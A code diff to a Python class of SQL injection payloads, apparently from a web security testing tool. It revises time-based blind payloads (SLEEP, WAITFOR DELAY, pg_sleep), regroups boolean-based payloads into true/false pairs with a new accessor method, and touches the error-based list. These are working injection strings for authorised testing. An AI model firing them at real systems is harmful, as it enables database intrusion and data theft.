@@ -74,29 +74,30 @@ class SQLiPayloads:
     ]
 
     TIME_BASED_BLIND = [
+       "1' AND SLEEP(5)#",
+        "1' AND SLEEP(5)-- -",
+        "' OR (SELECT SLEEP(5))='",
         "'; WAITFOR DELAY '0:0:5'--",
         "1'; WAITFOR DELAY '0:0:5'--",
         "'; SELECT SLEEP(5)--",
         "1'; SELECT SLEEP(5)--",
         "'; BENCHMARK(5000000,MD5('test'))--",
-        "1' AND SLEEP(5)--",
-        "1' OR SLEEP(5)--",
+        "1' OR SLEEP(5)-- -",
         "'; pg_sleep(5)--",
         "1'; pg_sleep(5)--",
     ]
 
-    BOOLEAN_BASED_BLIND = [
-        "1' AND '1'='1",
-        "1' AND '1'='2",
-        "1' AND 1=1--",
-        "1' AND 1=2--",
-        "1' AND SUBSTRING(version(),1,1)='5'--",
-        "1' AND ASCII(SUBSTRING(database(),1,1))>97--",
-        "' AND (SELECT COUNT(*) FROM users)>0--",
-        "' AND (SELECT LENGTH(database()))>0--",
+    BOOLEAN_BASED_PAIRS = [
+        ("1' AND '1'='1", "1' AND '1'='2"),
+        ("1' AND 1=1#",   "1' AND 1=2#"),
+        ("1' AND 1=1-- ", "1' AND 1=2-- "),
+        ("1' OR 1=1#",    "1' AND 1=0#"),
+        ("' AND (SELECT 1)=1-- ", "' AND (SELECT 1)=2-- "),
+        
     ]
 
     ERROR_BASED = [
+        
         "' AND 1=CONVERT(int,(SELECT @@version))--",
         "' AND 1=CAST((SELECT @@version) AS int)--",
         "' AND extractvalue(1,concat(0x7e,version()))--",
@@ -156,6 +157,15 @@ class SQLiPayloads:
             dict[str, list[str]]: Database error signature mappings
         """
         return cls.ERROR_SIGNATURES
+    @classmethod
+    def get_boolean_pairs(cls) -> list[tuple[str, str]]:
+        """
+        Get paired True/False payloads for boolean-based testing
+        
+        Returns:
+            list[tuple[str, str]]: Pairs of (true_payload, false_payload)
+        """
+        return cls.BOOLEAN_BASED_PAIRS
 
 
 class AuthPayloads:
